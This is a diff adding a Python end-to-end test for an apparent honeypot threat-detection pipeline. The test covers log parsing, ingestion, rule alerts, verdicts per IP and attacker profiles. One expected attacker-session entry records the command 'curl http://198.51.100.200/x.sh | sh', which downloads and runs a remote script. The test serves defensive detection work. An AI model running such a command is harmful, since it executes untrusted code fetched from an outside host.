@@ -1,0 +1,64 @@
+import os
+from datetime import datetime, timedelta
+
+import log_parser
+import rule_engine
+import threatIntel
+from conftest import REPO
+
+SENSOR = "sensor-1"
+
+
+def test_from_log_files_to_verdicts(client, db, now):
+    state = {}
+    modules = {name: "enabled" for name in log_parser.MODULE_PARSERS}
+    events = log_parser.parse_all_modules(str(REPO / "tests" / "samples"), modules, state)
+    now -= timedelta(minutes=now.minute % 3)
+    newest = max(datetime.fromisoformat(e["timestamp"].replace("Z", "+00:00")) for e in events)
+    for event in events:
+        moment = datetime.fromisoformat(event["timestamp"].replace("Z", "+00:00")) + (now - newest)
+        event["timestamp"] = rule_engine._format_utc_iso(moment)
+
+    db["sensors"].insert_one({"sensor_id": SENSOR})
+    response = client.post("/api/ingest", json={"sensor_id": SENSOR, "batch": events},
+                           headers={"X-SSL-Client-CN": SENSOR})
+    assert response.get_json() == {"status": "ok", "ingested": len(events), "duplicates": 0}
+
+    summary = rule_engine.run_due_rules(now=now, mongo_uri=os.environ["MONGO_URI"], db_name=db.name)
+    assert summary["executed"] == summary["due"] == len(rule_engine.load_rules())
+    triggered = {}
+    for alert in db["alerts"].find():
+        triggered.setdefault(alert["ip"], set()).add(alert["rule_id"])
+    assert triggered == {
+        "203.0.113.10": {"MLS008", "MLS009", "MLS010"},
+        "203.0.113.20": {"MLS003", "MLS004"},
+        "203.0.113.30": {"MLS006"},
+        "203.0.113.40": {"MLS007"},
+        "203.0.113.50": {"MLS014"},
+        "203.0.113.60": {"MLS011", "MLS015"},
+        "203.0.113.70": {"MLS001", "MLS011", "MLS015"},
+        "203.0.113.80": {"MLS016", "MLS017", "MLS018"},
+        "203.0.113.81": {"MLS016"},
+    }
+
+    threatIntel.recompute_threats(db)
+    verdicts = {t["ip"]: t["verdict"] for t in client.get("/api/threats").get_json()}
+    assert verdicts == {
+        "203.0.113.10": "malicious",
+        "203.0.113.20": "malicious",
+        "203.0.113.30": "benign",
+        "203.0.113.40": "suspicious",
+        "203.0.113.50": "suspicious",
+        "203.0.113.60": "malicious",
+        "203.0.113.70": "malicious",
+        "203.0.113.80": "malicious",
+        "203.0.113.81": "suspicious",
+        "198.51.100.30": "benign",
+        "198.51.100.80": "benign",
+    }
+
+    profile = client.get("/api/attackers/203.0.113.10").get_json()
+    assert [c["command"] for s in profile["sessions"] for c in s["commands"]] == [
+        "id", "curl http://198.51.100.200/x.sh | sh"]
+
+    assert rule_engine.run_due_rules(now=now, mongo_uri=os.environ["MONGO_URI"], db_name=db.name)["alerts"] == 0
